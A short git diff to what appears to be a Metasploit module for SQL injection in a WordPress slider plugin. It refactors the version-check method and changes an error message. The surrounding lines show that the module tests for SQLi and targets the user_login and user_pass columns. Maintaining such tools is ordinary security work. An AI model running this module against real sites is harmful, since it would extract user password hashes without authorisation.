@@ -48,13 +48,14 @@ class MetasploitModule < Msf::Auxiliary
     ]
   end
 
-  def check
+  def check_host(_ip)
     res = send_request_raw({
       'method' => 'GET',
       'uri' => target_uri.path
     })
-    fail_with Failure::Unreachable, 'Connection failed' unless res
-    if res && res.body =~ /idangerous.chopslider-(\d\.\d).css-css/
+    return Msf::Exploit::CheckCode::Unknown('No response from target') unless res
+
+    if res.body =~ /idangerous.chopslider-(\d\.\d).css-css/
       v = Rex::Version.new(Regexp.last_match(1))
       print_status "Version detected: #{v}"
       if v <= Rex::Version.new('3.4')
@@ -96,7 +97,7 @@ class MetasploitModule < Msf::Auxiliary
     end
 
     unless @sqli.test_vulnerable
-      print_bad("#{peer} - Testing of SQLi failed.  If this is time based, try increasing SqliDelay.")
+      print_bad('Testing of SQLi failed.  If this is time based, try increasing SqliDelay.')
       return
     end
     columns = ['user_login', 'user_pass']
